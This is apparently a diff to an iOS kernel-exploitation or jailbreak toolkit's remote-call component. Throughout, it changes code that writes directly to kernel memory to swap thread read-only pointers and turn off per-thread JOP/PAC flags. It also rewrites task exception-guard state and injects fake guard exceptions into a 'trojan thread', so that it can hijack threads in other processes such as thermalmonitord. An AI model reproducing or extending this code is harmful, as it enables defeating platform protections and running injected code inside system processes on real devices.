@@ -280,7 +280,7 @@ static BOOL rc_disable_excguard_kill_checked(uint64_t task) {
     uint32_t after = before;
     after &= ~(RC_TASK_EXC_GUARD_MP_CORPSE | RC_TASK_EXC_GUARD_MP_FATAL);
     after |= RC_TASK_EXC_GUARD_MP_DELIVER;
-    ds_kwrite32(addr, after);
+    ds_kwrite32_exact(addr, after);
 
     uint32_t verify = ds_kread32(addr);
     if ((verify & (RC_TASK_EXC_GUARD_MP_CORPSE | RC_TASK_EXC_GUARD_MP_FATAL)) ||
@@ -366,6 +366,29 @@ void mig_bypass_monitor_threads(uint64_t thread1, uint64_t thread2) { }
 - (BOOL)runFirstLandingPaciaProbeWithResult:(NSMutableString *)result exceptionPort:(mach_port_t)exceptionPort exception:(excmsg *)exc thread:(uint64_t)thread firstPortAddr:(uint64_t)firstPortAddr;
 @end
 
+static int rc_same_ptr(uint64_t a, uint64_t b);
+
+#define RC_BAD_THREAD_MAX 32
+static uint64_t gRcBadThreads[RC_BAD_THREAD_MAX];
+static int gRcBadThreadCount = 0;
+static pthread_mutex_t gRcBadThreadLock = PTHREAD_MUTEX_INITIALIZER;
+static int rc_thread_is_blacklisted(uint64_t t) {
+    pthread_mutex_lock(&gRcBadThreadLock);
+    int bad = 0;
+    for (int i = 0; i < gRcBadThreadCount; i++) if (rc_same_ptr(gRcBadThreads[i], t)) { bad = 1; break; }
+    pthread_mutex_unlock(&gRcBadThreadLock);
+    return bad;
+}
+static void rc_thread_blacklist(uint64_t t) {
+    if (!t) return;
+    pthread_mutex_lock(&gRcBadThreadLock);
+    for (int i = 0; i < gRcBadThreadCount; i++) if (rc_same_ptr(gRcBadThreads[i], t)) { pthread_mutex_unlock(&gRcBadThreadLock); return; }
+    if (gRcBadThreadCount < RC_BAD_THREAD_MAX) gRcBadThreads[gRcBadThreadCount++] = t;
+    else { memmove(&gRcBadThreads[0], &gRcBadThreads[1], sizeof(uint64_t) * (RC_BAD_THREAD_MAX - 1)); gRcBadThreads[RC_BAD_THREAD_MAX - 1] = t; }
+    pthread_mutex_unlock(&gRcBadThreadLock);
+    printf("(rc) blacklisted bad thread=0x%llx\n", (unsigned long long)t);
+}
+
 static bool rc_scan_tro_range(uint64_t start, uint64_t len, uint64_t needleVal,
                               uint64_t exceptionMask, uint64_t taskAddr, uint64_t currThread,
                               int iter, bool *foundAny) {
@@ -383,7 +406,7 @@ static bool rc_scan_tro_range(uint64_t start, uint64_t len, uint64_t needleVal,
         fflush(stdout);
         if (checkVal != exceptionMask && checkVal2 != exceptionMask) continue;
         if (foundAny) *foundAny = true;
-        if (thread_get_task(currThread) != taskAddr) {
+        if (!rc_same_ptr(thread_get_task(currThread), taskAddr)) {
             printf("(rc) target thread task mismatch, skip writing\n");
             fflush(stdout);
             return false;
@@ -397,7 +420,7 @@ static bool rc_scan_tro_range(uint64_t start, uint64_t len, uint64_t needleVal,
         printf("(rc) [iter %d] TRO swap: writing target tro=0x%llx to addr=0x%llx\n",
                iter, (unsigned long long)tro, (unsigned long long)swapAddr);
         fflush(stdout);
-        if (ds_kwrite64_checked(swapAddr, tro)) {
+        if (ds_kwrite64_exact(swapAddr, tro)) {
             printf("(rc) TRO swap SUCCESS!\n");
             fflush(stdout);
             return true;
@@ -425,15 +448,40 @@ static bool rc_scan_tro_range(uint64_t start, uint64_t len, uint64_t needleVal,
 //   - stop() restores the original thread state (run-loop check-in),
 //     resume() re-injects the guard.
 // ---------------------------------------------------------------------------
-#define RC_TERM_THREAD_MACHINE_FLAGS 0x100ULL
-#define RC_TERM_THREAD_OPTIONS       0xc8ULL
+static inline uint32_t rc_thread_machine_flags_off(void) {
+    if (gProfileExtra.remote_call_valid && gProfileExtra.rc_thread_machine_flags) return gProfileExtra.rc_thread_machine_flags;
+    uint32_t off = gProfileExtra.thread_jop_flags;
+    if (!off && off_thread_machine_contextdata >= 8) off = off_thread_machine_contextdata - 8;
+    return off ? off : 0x100U;
+}
+static inline uint32_t rc_thread_options_off(void) {
+    if (gProfileExtra.remote_call_valid && gProfileExtra.rc_thread_options) return gProfileExtra.rc_thread_options;
+    return off_thread_options ? off_thread_options : 0xc8U;
+}
+#define RC_TERM_THREAD_MACHINE_FLAGS ((uint64_t)rc_thread_machine_flags_off())
+#define RC_TERM_THREAD_OPTIONS       ((uint64_t)rc_thread_options_off())
 #define RC_TERM_TH_IN_MACH_EXCEPTION 0x8000ULL
 #define RC_TERM_AST_MACH_EXCEPTION   0x1000ULL
 #define RC_TERM_FAKE_LR              0x401ULL
 #define RC_TERM_EXC_BEHAVIOR         (EXCEPTION_STATE | MACH_EXCEPTION_CODES)
 #define RC_TERM_GUARD_CODE           (((uint64_t)1ULL << 61) | ((uint64_t)0x00100000ULL << 32) | 0x4141ULL)
+static int g_rc_disable_synthetic_next = 0;
+void rc_set_next_init_no_synthetic(int enable) { g_rc_disable_synthetic_next = enable ? 1 : 0; }
 
 static uint64_t rc_unpac39_ptr(uint64_t v);
+
+// Compare kernel pointers independent of wide-VA MTE tag/PAC nibble.  Raw
+// pointers read from fields and normalized pointers from helpers can differ
+// only in those top bits; equality checks must canonicalize both sides.
+static int rc_same_ptr(uint64_t a, uint64_t b) {
+    if (!a || !b) return 0;
+    return lara_profile_normalize_ptr(a) == lara_profile_normalize_ptr(b);
+}
+
+static int rc_thread_belongs_to_task(uint64_t thread, uint64_t task) {
+    if (!rc_is_kernel_ptr(thread) || !rc_is_kernel_ptr(task)) return 0;
+    return rc_same_ptr(thread_get_task(thread), task);
+}
 
 typedef struct {
     int active;
@@ -466,10 +514,10 @@ static int rc_term_task_has_thread(uint64_t task, uint64_t thread) {
     if (!ds_kread64_checked(task + off_task_threads_next, &first) || !rc_is_kernel_ptr(first)) return 0;
     uint64_t scan = first;
     for (int i = 0; i < 256 && rc_is_kernel_ptr(scan); i++) {
-        if (scan == thread) return 1;
+        if (rc_same_ptr(scan, thread)) return 1;
         uint64_t next = 0;
         if (!ds_kread64_checked(scan + off_thread_task_threads_next, &next)) break;
-        if (!rc_is_kernel_ptr(next) || next == scan || next == task + off_task_threads_next) break;
+        if (!rc_is_kernel_ptr(next) || rc_same_ptr(next, scan) || rc_same_ptr(next, task + off_task_threads_next)) break;
         scan = next;
     }
     return 0;
@@ -484,7 +532,7 @@ static int rc_term_snapshot_threads(uint64_t task, uint64_t *out, int max) {
         out[n++] = scan;
         uint64_t next = 0;
         if (!ds_kread64_checked(scan + off_thread_task_threads_next, &next)) break;
-        if (!rc_is_kernel_ptr(next) || next == scan || next == task + off_task_threads_next) break;
+        if (!rc_is_kernel_ptr(next) || rc_same_ptr(next, scan) || rc_same_ptr(next, task + off_task_threads_next)) break;
         scan = next;
     }
     return n;
@@ -504,8 +552,19 @@ static uint64_t rc_term_find_new_thread(uint64_t task, const uint64_t *before, i
 static int rc_term_task_still_alive(uint64_t task, int pid) {
     if (!rc_is_kernel_ptr(task) || pid <= 0) return 0;
     uint64_t proc = procbypid((pid_t)pid);
-    if (!rc_is_kernel_ptr(proc)) return 0;
-    return proc_task(proc) == task;
+    if (rc_is_kernel_ptr(proc)) return rc_same_ptr(proc_task(proc), task);
+    // procbypid can fail transiently when ANE kreads are under load (or after
+    // the socket carrier is being torn down).  Do not treat that as "target
+    // exited" and skip restoring its exception guard/action state: probe the
+    // task's thread list directly instead.
+    uint64_t threads[4] = {0};
+    if (rc_term_snapshot_threads(task, threads, 4) > 0) {
+        printf("(rc.term) procbypid(%d) unavailable; task 0x%llx still has threads, assuming alive\n",
+               pid, (unsigned long long)task);
+        fflush(stdout);
+        return 1;
+    }
+    return 0;
 }
 
 static int rc_term_readbuf(uint64_t va, void *out, size_t len) {
@@ -543,15 +602,128 @@ static int rc_term_writebuf(uint64_t va, const void *in, size_t len) {
     return 0;
 }
 
+#define RC_EXCGUARD_MAX 16
+typedef struct { uint64_t task; int pid; uint32_t original; int refs; int pending; } rc_excguard_entry_t;
+static rc_excguard_entry_t gRcExcGuard[RC_EXCGUARD_MAX];
+static pthread_mutex_t gRcExcGuardLock = PTHREAD_MUTEX_INITIALIZER;
+
+static void rc_excguard_sweep(void) {
+    pthread_mutex_lock(&gRcExcGuardLock);
+    for (int i = 0; i < RC_EXCGUARD_MAX; i++) {
+        if (!gRcExcGuard[i].task) continue;
+        int alive = rc_term_task_still_alive(gRcExcGuard[i].task, gRcExcGuard[i].pid);
+        if (!alive) {
+            if (gRcExcGuard[i].refs || gRcExcGuard[i].pending)
+                printf("(rc.excguard) sweep dropping dead task=0x%llx pid=%d refs=%d\n",
+                       (unsigned long long)gRcExcGuard[i].task, gRcExcGuard[i].pid, gRcExcGuard[i].refs);
+            gRcExcGuard[i].refs = 0; gRcExcGuard[i].pending = 0; gRcExcGuard[i].task = 0;
+            continue;
+        }
+        if (gRcExcGuard[i].refs == 0 && gRcExcGuard[i].pending) {
+            ds_kwrite32_exact(gRcExcGuard[i].task + off_task_task_exc_guard, gRcExcGuard[i].original);
+            uint32_t v = ds_kread32(gRcExcGuard[i].task + off_task_task_exc_guard);
+            if (v == gRcExcGuard[i].original) {
+                printf("(rc.excguard) sweep restored pending task=0x%llx\n", (unsigned long long)gRcExcGuard[i].task);
+                gRcExcGuard[i].pending = 0; gRcExcGuard[i].task = 0;
+            }
+        }
+    }
+    pthread_mutex_unlock(&gRcExcGuardLock);
+}
+
+static BOOL rc_excguard_acquire(uint64_t task, int pid, uint32_t *origOut) {
+    if (!rc_is_kernel_ptr(task) || !off_task_task_exc_guard) return NO;
+    rc_excguard_sweep();
+    pthread_mutex_lock(&gRcExcGuardLock);
+    for (int i = 0; i < RC_EXCGUARD_MAX; i++) {
+        if (gRcExcGuard[i].task && rc_same_ptr(gRcExcGuard[i].task, task) && (gRcExcGuard[i].refs || gRcExcGuard[i].pending)) {
+            if (!gRcExcGuard[i].refs && gRcExcGuard[i].pending) {
+                gRcExcGuard[i].pending = 0;
+                gRcExcGuard[i].pid = pid;
+                // Re-arm from original (pending restore failed earlier).
+                uint32_t before = gRcExcGuard[i].original;
+                uint32_t after = before;
+                after &= ~(RC_TASK_EXC_GUARD_MP_CORPSE | RC_TASK_EXC_GUARD_MP_FATAL);
+                after |= RC_TASK_EXC_GUARD_MP_DELIVER;
+                ds_kwrite32_exact(task + off_task_task_exc_guard, after);
+            }
+            gRcExcGuard[i].refs++;
+            if (origOut) *origOut = gRcExcGuard[i].original;
+            pthread_mutex_unlock(&gRcExcGuardLock);
+            return YES;
+        }
+    }
+    int slot = -1;
+    for (int i = 0; i < RC_EXCGUARD_MAX; i++) if (!gRcExcGuard[i].task) { slot = i; break; }
+    if (slot < 0) { pthread_mutex_unlock(&gRcExcGuardLock); return NO; }
+    uint32_t before = ds_kread32(task + off_task_task_exc_guard);
+    if (before & 0xffff0000U) { pthread_mutex_unlock(&gRcExcGuardLock); return NO; }
+    uint32_t after = before;
+    after &= ~(RC_TASK_EXC_GUARD_MP_CORPSE | RC_TASK_EXC_GUARD_MP_FATAL);
+    after |= RC_TASK_EXC_GUARD_MP_DELIVER;
+    ds_kwrite32_exact(task + off_task_task_exc_guard, after);
+    uint32_t verify = ds_kread32(task + off_task_task_exc_guard);
+    if ((verify & (RC_TASK_EXC_GUARD_MP_CORPSE | RC_TASK_EXC_GUARD_MP_FATAL)) ||
+        !(verify & RC_TASK_EXC_GUARD_MP_DELIVER)) {
+        pthread_mutex_unlock(&gRcExcGuardLock);
+        return NO;
+    }
+    gRcExcGuard[slot].task = task;
+    gRcExcGuard[slot].pid = pid;
+    gRcExcGuard[slot].original = before;
+    gRcExcGuard[slot].refs = 1;
+    if (origOut) *origOut = before;
+    pthread_mutex_unlock(&gRcExcGuardLock);
+    return YES;
+}
+
+static void rc_excguard_release(uint64_t task, int targetAlive) {
+    uint32_t original = 0;
+    int restore = 0;
+    pthread_mutex_lock(&gRcExcGuardLock);
+    for (int i = 0; i < RC_EXCGUARD_MAX; i++) {
+        if (gRcExcGuard[i].refs && rc_same_ptr(gRcExcGuard[i].task, task)) {
+            gRcExcGuard[i].refs--;
+            if (gRcExcGuard[i].refs <= 0) {
+                original = gRcExcGuard[i].original;
+                gRcExcGuard[i].refs = 0;
+                gRcExcGuard[i].task = 0;
+                restore = targetAlive ? 1 : 0;
+            }
+            break;
+        }
+    }
+    pthread_mutex_unlock(&gRcExcGuardLock);
+    if (restore && off_task_task_exc_guard) {
+        ds_kwrite32_exact(task + off_task_task_exc_guard, original);
+        uint32_t verify = ds_kread32(task + off_task_task_exc_guard);
+        if (verify != original) {
+            // Keep a pending-restore entry; sweep retries while target alive.
+            pthread_mutex_lock(&gRcExcGuardLock);
+            for (int i = 0; i < RC_EXCGUARD_MAX; i++) {
+                if (!gRcExcGuard[i].task) {
+                    gRcExcGuard[i].task = task; gRcExcGuard[i].pid = 0;
+                    gRcExcGuard[i].original = original; gRcExcGuard[i].refs = 0;
+                    gRcExcGuard[i].pending = 1; break;
+                }
+            }
+            pthread_mutex_unlock(&gRcExcGuardLock);
+            printf("(rc.excguard) restorePending task=0x%llx (will retry)\n", (unsigned long long)task);
+        }
+    }
+}
+
 static int rc_term_write64_exact(uint64_t va, uint64_t val) {
-    return ds_kwrite64_checked(va, val) ? 0 : -1;
+    // Exact/no-readback write (bypasses socket baseline/readback) for blocked
+    // helper TRO/mutex/options/task_exc_guard writes.
+    return ds_kwrite64_exact(va, val) ? 0 : -1;
 }
 
 static int rc_term_kmax64(uint64_t va, uint64_t val) {
     uint64_t old = 0;
     if (!ds_kread64_checked(va, &old)) return -1;
     if (val <= old) return 0;
-    return ds_kwrite64_checked(va, val) ? 0 : -1;
+    return ds_kwrite64_exact(va, val) ? 0 : -1;
 }
 
 static int rc_term_clear_in_mach_exception(uint64_t thread) {
@@ -559,7 +731,7 @@ static int rc_term_clear_in_mach_exception(uint64_t thread) {
     if (!ds_kread64_checked(thread + RC_TERM_THREAD_OPTIONS, &q)) return 0;
     if (!(q & RC_TERM_TH_IN_MACH_EXCEPTION)) return 1;
     uint64_t nq = q & ~RC_TERM_TH_IN_MACH_EXCEPTION;
-    if (!ds_kwrite64_checked(thread + RC_TERM_THREAD_OPTIONS, nq)) return 0;
+    if (!ds_kwrite64_exact(thread + RC_TERM_THREAD_OPTIONS, nq)) return 0;
     uint64_t q2 = 0;
     if (!ds_kread64_checked(thread + RC_TERM_THREAD_OPTIONS, &q2)) return 0;
     return !(q2 & RC_TERM_TH_IN_MACH_EXCEPTION);
@@ -575,7 +747,7 @@ static int rc_term_disable_user_jop_save(uint64_t thread, uint64_t *origOut, int
     printf("(rc.term) jop: thread=0x%llx flags_q=0x%llx flags=0x%x\n",
            (unsigned long long)thread, (unsigned long long)q, (uint32_t)q);
     if (q & 1ULL) return 1;
-    if (!ds_kwrite64_checked(thread + RC_TERM_THREAD_MACHINE_FLAGS, q | 1ULL)) return 0;
+    if (!ds_kwrite64_exact(thread + RC_TERM_THREAD_MACHINE_FLAGS, q | 1ULL)) return 0;
     uint64_t q2 = 0;
     if (!ds_kread64_checked(thread + RC_TERM_THREAD_MACHINE_FLAGS, &q2)) return 0;
     printf("(rc.term) jop: flags_after=0x%llx ok=%d\n", (unsigned long long)q2, (int)(q2 & 1ULL));
@@ -598,16 +770,16 @@ static int rc_term_inject_guard(rc_term_session_t *s, uint64_t thread, uint64_t 
     uint32_t newGuard = (guard | 0x10U) & ~(0x40U | 0x80U);
     if (newGuard != guard) {
         uint64_t nq = (gq & 0xffffffffULL) | ((uint64_t)newGuard << 32);
-        if (!ds_kwrite64_checked(task + off_task_task_exc_guard - 4, nq)) return 0;
+        if (!ds_kwrite64_exact(task + off_task_task_exc_guard - 4, nq)) return 0;
     }
     uint64_t osType = ((uint64_t)12ULL << 32) | 23ULL; // EXC_GUARD / OS_REASON_GUARD
-    if (!ds_kwrite64_checked(thread + off_thread_mach_exc_info_os_reason, osType)) return 0;
-    if (!ds_kwrite64_checked(thread + off_thread_mach_exc_info_code, guardCode)) return 0;
-    if (!ds_kwrite64_checked(thread + off_thread_mach_exc_info_code + 8, 0)) return 0;
+    if (!ds_kwrite64_exact(thread + off_thread_mach_exc_info_os_reason, osType)) return 0;
+    if (!ds_kwrite64_exact(thread + off_thread_mach_exc_info_code, guardCode)) return 0;
+    if (!ds_kwrite64_exact(thread + off_thread_mach_exc_info_code + 8, 0)) return 0;
     uint64_t astq = 0;
     if (!ds_kread64_checked(thread + off_thread_ast - 4, &astq)) return 0;
     uint64_t astnq = astq | (RC_TERM_AST_MACH_EXCEPTION << 32);
-    if (!ds_kwrite64_checked(thread + off_thread_ast - 4, astnq)) return 0;
+    if (!ds_kwrite64_exact(thread + off_thread_ast - 4, astnq)) return 0;
     uint64_t astq2 = 0;
     if (!ds_kread64_checked(thread + off_thread_ast - 4, &astq2)) return 0;
     uint32_t ast = (uint32_t)(astq2 >> 32);
@@ -618,11 +790,11 @@ static int rc_term_inject_guard(rc_term_session_t *s, uint64_t thread, uint64_t 
     uint64_t cpu = 0;
     if (ds_kread64_checked(thread + rc_thread_cpu_offset(), &cpu) && rc_is_kernel_ptr(cpu)) {
         uint64_t active = 0;
-        if (ds_kread64_checked(cpu + 0x30ULL, &active) && active == thread) {
+        if (ds_kread64_checked(cpu + 0x30ULL, &active) && rc_same_ptr(active, thread)) {
             uint64_t pq = 0;
             if (ds_kread64_checked(cpu + 0x4cULL - 4, &pq)) {
                 uint64_t pnq = pq | (RC_TERM_AST_MACH_EXCEPTION << 32);
-                (void)ds_kwrite64_checked(cpu + 0x4cULL - 4, pnq);
+                (void)ds_kwrite64_exact(cpu + 0x4cULL - 4, pnq);
             }
         }
     }
@@ -632,6 +804,7 @@ static int rc_term_inject_guard(rc_term_session_t *s, uint64_t thread, uint64_t 
     return 1;
 }
 
+static volatile int gRcInflight = 0;
 static uint64_t rc_term_session_call(rc_term_session_t *s, uint64_t fn,
                                      const uint64_t *args, int nargs,
                                      const uint64_t *data19, int ndata,
@@ -747,6 +920,11 @@ static int rc_term_resume_synthetic(rc_term_session_t *s, uint64_t resumeFn,
         s->pending = *outOrig;
         s->havePending = 1;
     }
+    if (gotOrig && !gotSynth) {
+        printf("(rc.term) resume_synth: original thread resumeFn returned 0x%llx (synthPort=0x%llx); synthetic guard never arrived\n",
+               (unsigned long long)outOrig->threadState.__x[0], (unsigned long long)synthPort);
+        fflush(stdout);
+    }
     printf("(rc.term) resume_synth: gotOrig=%d gotSynth=%d\n", gotOrig, gotSynth);
     fflush(stdout);
     return gotOrig && gotSynth;
@@ -853,10 +1031,10 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     if (self.threadList.count) {
         for (NSNumber *n in self.threadList) {
             uint64_t t = n.unsignedLongLongValue;
-            if (rc_is_kernel_ptr(t) && thread_get_task(t) == _taskAddr) clearguardexc(t);
+            if (rc_is_kernel_ptr(t) && rc_same_ptr(thread_get_task(t), _taskAddr)) clearguardexc(t);
         }
     }
-    if (rc_is_kernel_ptr(_trojanThreadAddr) && thread_get_task(_trojanThreadAddr) == _taskAddr) {
+    if (rc_is_kernel_ptr(_trojanThreadAddr) && rc_same_ptr(thread_get_task(_trojanThreadAddr), _taskAddr)) {
         clearguardexc(_trojanThreadAddr);
     }
     // thread_ro lives in the RO zone (SPTM-protected). Never kwrite tro+0x30 or
@@ -879,14 +1057,17 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
         printf("(rc.term) target pid=%d task=0x%llx is gone; skipping target state restore\n",
                _pid, (unsigned long long)_taskAddr);
         fflush(stdout);
-        _targetExcGuardSaved = false;
+        if (_targetExcGuardSaved) {
+            rc_excguard_release(_taskAddr, 0);
+            _targetExcGuardSaved = false;
+        }
         _trojanThreadAddr = 0;
         _injectedTro = 0;
         return;
     }
     [self restoreInjectedThreadState];
     if (_targetExcGuardSaved) {
-        ds_kwrite32(_taskAddr + off_task_task_exc_guard, _targetExcGuardOriginal);
+        rc_excguard_release(_taskAddr, 1);
         _targetExcGuardSaved = false;
     }
 }
@@ -975,19 +1156,19 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
         pthread_cancel(pthread);
         return false;
     }
-    if (!ds_kwrite64_checked(dummyMutexAddr, (uint64_t)_selfThreadCtid)) {
+    if (!ds_kwrite64_exact(dummyMutexAddr, (uint64_t)_selfThreadCtid)) {
         uint64_t now = 0;
         ds_kread64_checked(dummyMutexAddr, &now);
         printf("(rc) failed to arm dummy thread mutex (now=0x%llx expect=0x%x); aborting TRO swap\n",
                (unsigned long long)now, _selfThreadCtid);
         fflush(stdout);
-        ds_kwrite64_checked(dummyMutexAddr, dummyMutexOrig);
+        ds_kwrite64_exact(dummyMutexAddr, dummyMutexOrig);
         pthread_cancel(pthread);
         return false;
     }
     dummyMutexArmed = true;
     if (!threadresume(machThread)) {
-        ds_kwrite64_checked(dummyMutexAddr, dummyMutexOrig);
+        ds_kwrite64_exact(dummyMutexAddr, dummyMutexOrig);
         pthread_cancel(pthread);
         return false;
     }
@@ -1039,7 +1220,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                    i, (unsigned long long)slot, (unsigned long long)needleVal,
                    (unsigned long long)targetTro);
             fflush(stdout);
-            if (ds_kwrite64_checked(slot, targetTro)) {
+            if (ds_kwrite64_exact(slot, targetTro)) {
                 uint64_t back = 0;
                 ds_kread64_checked(slot, &back);
                 swapDone = (back == targetTro);
@@ -1084,8 +1265,8 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                (unsigned long long)dummy430,
                (unsigned long long)ds_kread64(currThread + 0x430ULL));
         fflush(stdout);
-        if (!ds_kwrite64_checked(dummyMutexAddr, 0x40000000ULL)) {
-            ds_kwrite32(dummyMutexAddr, 0x40000000U);
+        if (!ds_kwrite64_exact(dummyMutexAddr, 0x40000000ULL)) {
+            ds_kwrite32_exact(dummyMutexAddr, 0x40000000U);
         }
         thread_set_exception_ports(_dummyThreadMach, 0,
                                    swapDone ? exceptionPort : MACH_PORT_NULL,
@@ -1282,16 +1463,20 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
 - (NSUInteger)doRemoteCallStableWithTimeout:(int)timeout functionName:(char *)name functionPointer:(void*)pcAddr
                             args:(uint64_t *)args argCount:(NSUInteger)argCount
 {
+    __sync_fetch_and_add(&gRcInflight, 1);
+    NSUInteger ret = 0;
     if (_termSession) {
         int t = (timeout > 10000) ? timeout : 10000;
-        return (NSUInteger)rc_term_session_call((rc_term_session_t *)_termSession,
+        ret = (NSUInteger)rc_term_session_call((rc_term_session_t *)_termSession,
             (uint64_t)(uintptr_t)pcAddr, args, (int)argCount, NULL, 0, t);
-    }
-    if (!_creatingExtraThread)
-        //return do_remote_call_temp(timeout, name, x0, x1, x2, x3, x4, x5, x6, x7);
-        return [self doRemoteCallTempWithTimeout:timeout functionName:name functionPointer:pcAddr args:args argCount:argCount];
-    return [self doRemoteCallInternalTimeout:timeout exceptionPort:_secondExceptionPort lrMarker:(_secondThreadReturnTrap ?: FAKE_LR_TROJAN)
+    } else if (!_creatingExtraThread) {
+        ret = [self doRemoteCallTempWithTimeout:timeout functionName:name functionPointer:pcAddr args:args argCount:argCount];
+    } else {
+        ret = [self doRemoteCallInternalTimeout:timeout exceptionPort:_secondExceptionPort lrMarker:(_secondThreadReturnTrap ?: FAKE_LR_TROJAN)
                                 functionName:name functionPointer:pcAddr args:args argCount:argCount];
+    }
+    __sync_fetch_and_sub(&gRcInflight, 1);
+    return ret;
 }
 
 //uint64_t do_remote_call_temp(int timeout, const char *name,
@@ -1568,7 +1753,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
             printf("(rc.term) synthetic exit confirmed=%d\n", synthGone);
             if (!synthGone && rc_is_kernel_ptr(s->thread)) {
                 if (s->jopSaved && rc_term_task_has_thread(s->task, s->thread)) {
-                    (void)ds_kwrite64_checked(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
+                    (void)ds_kwrite64_exact(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
                     s->jopSaved = 0;
                 }
                 if (rc_term_task_has_thread(s->task, s->thread)) clearguardexc(s->thread);
@@ -1591,7 +1776,7 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
             fflush(stdout);
             // Restore original thread JOP flags / clear its exception action.
             if (targetAlive && s->origJopSaved && rc_is_kernel_ptr(s->origThread) && rc_term_task_has_thread(s->task, s->origThread)) {
-                (void)ds_kwrite64_checked(s->origThread + RC_TERM_THREAD_MACHINE_FLAGS, s->origJopOriginal);
+                (void)ds_kwrite64_exact(s->origThread + RC_TERM_THREAD_MACHINE_FLAGS, s->origJopOriginal);
                 s->origJopSaved = 0;
             }
             if (targetAlive && !s->origActionsCleared && rc_is_kernel_ptr(s->origThread) && rc_term_task_has_thread(s->task, s->origThread)) {
@@ -1608,11 +1793,17 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
         } else if (s->active) {
             int stopped = rc_term_session_stop(s, 1500);
             if (stopped) {
+                // Let the kernel finish the exception-reply -> user-mode
+                // transition before touching JOP flags/actions.  Restoring
+                // immediately raced that async conversion and could fault the
+                // restored target thread (thermalmonitord died after Powercuff
+                // destroy, #99).
+                usleep(100000);
                 if (s->jopSaved && rc_is_kernel_ptr(s->thread)) {
-                    (void)ds_kwrite64_checked(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
+                    (void)ds_kwrite64_exact(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
                     s->jopSaved = 0;
                 }
-                if (rc_is_kernel_ptr(s->thread) && thread_get_task(s->thread) == s->task) {
+                if (rc_is_kernel_ptr(s->thread) && rc_same_ptr(thread_get_task(s->thread), s->task)) {
                     clearguardexc(s->thread);
                 }
                 [self restoreInjectedTargetState];
@@ -1632,15 +1823,15 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
             }
         } else {
             if (s->jopSaved && rc_is_kernel_ptr(s->thread)) {
-                (void)ds_kwrite64_checked(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
+                (void)ds_kwrite64_exact(s->thread + RC_TERM_THREAD_MACHINE_FLAGS, s->jopOriginal);
                 s->jopSaved = 0;
             }
-            if (rc_is_kernel_ptr(s->thread) && thread_get_task(s->thread) == s->task) {
+            if (rc_is_kernel_ptr(s->thread) && rc_same_ptr(thread_get_task(s->thread), s->task)) {
                 clearguardexc(s->thread);
             }
             if (s->synthetic) {
                 if (s->origJopSaved && rc_is_kernel_ptr(s->origThread) && rc_term_task_has_thread(s->task, s->origThread)) {
-                    (void)ds_kwrite64_checked(s->origThread + RC_TERM_THREAD_MACHINE_FLAGS, s->origJopOriginal);
+                    (void)ds_kwrite64_exact(s->origThread + RC_TERM_THREAD_MACHINE_FLAGS, s->origJopOriginal);
                     s->origJopSaved = 0;
                 }
                 if (!s->origActionsCleared && rc_is_kernel_ptr(s->origThread) && rc_term_task_has_thread(s->task, s->origThread)) {
@@ -2002,14 +2193,13 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     }
     
     // Make sure the task won't crash after we handle an exception
-    _targetExcGuardOriginal = ds_kread32(_taskAddr + off_task_task_exc_guard);
-    _targetExcGuardSaved = true;
-    if (!rc_disable_excguard_kill_checked(_taskAddr)) {
+    if (!rc_excguard_acquire(_taskAddr, _pid, &_targetExcGuardOriginal)) {
         [self restoreInjectedTargetState];
         mach_port_destruct(mach_task_self_, firstExceptionPort, 0, 0);
         mach_port_destruct(mach_task_self_, secondExceptionPort, 0, 0);
         return -1;
     }
+    _targetExcGuardSaved = true;
     
     mach_exception_code_t guardCode = 0;
     EXC_GUARD_ENCODE_TYPE(guardCode, GUARD_TYPE_MACH_PORT);
@@ -2097,17 +2287,21 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
     int activeCandidateCount = 0;
     uint64_t candidates[16];
     int candidateCount = 0;
-    uint64_t anyCandidates[4];
+    uint64_t anyCandidates[8];
     int anyCandidateCount = 0;
     uint64_t scan = firstThread;
     for (int i = 0; i < 64 && rc_is_kernel_ptr(scan); i++) {
+        if (rc_thread_is_blacklisted(scan)) {
+            uint64_t nextSkip = 0;
+            if (!ds_kread64_checked(scan + off_thread_task_threads_next, &nextSkip)) break;
+            if (!rc_is_kernel_ptr(nextSkip) || rc_same_ptr(nextSkip, scan) || rc_same_ptr(nextSkip, _taskAddr + off_task_threads_next)) break;
+            scan = nextSkip;
+            continue;
+        }
         uint64_t tro = thread_get_t_tro(scan);
         if (rc_is_kernel_ptr(tro)) {
             uint64_t task = 0;
-            if (ds_kread64_checked(tro + off_thread_ro_tro_task, &task) && task == _taskAddr) {
-                uint64_t stateQ = 0;
-                bool stateOk = ds_kread64_checked(scan + 0x1f0ULL, &stateQ);
-                uint32_t tstate = (uint32_t)stateQ;
+            if (ds_kread64_checked(tro + off_thread_ro_tro_task, &task) && rc_same_ptr(task, _taskAddr)) {
                 uint64_t kstack = 0;
                 bool kstackOk = thread_get_kstackptr_checked(scan, &kstack);
                 if (kstackOk && kstack == 0) {
@@ -2122,27 +2316,23 @@ static uint64_t rc_term_find_spilled_tro(uint64_t kstack, uint64_t dummyTro) {
                     ds_kread64_checked(cpu + 0x30ULL, &active);
                 }
                 bool kstackValid = kstackOk && rc_is_kernel_ptr(kstack);
-                bool runnable = stateOk && (tstate & 0x04) && !(tstate & (0x01 | 0x02 | 0x08 | 0x10 | 0x20 | 0x80));
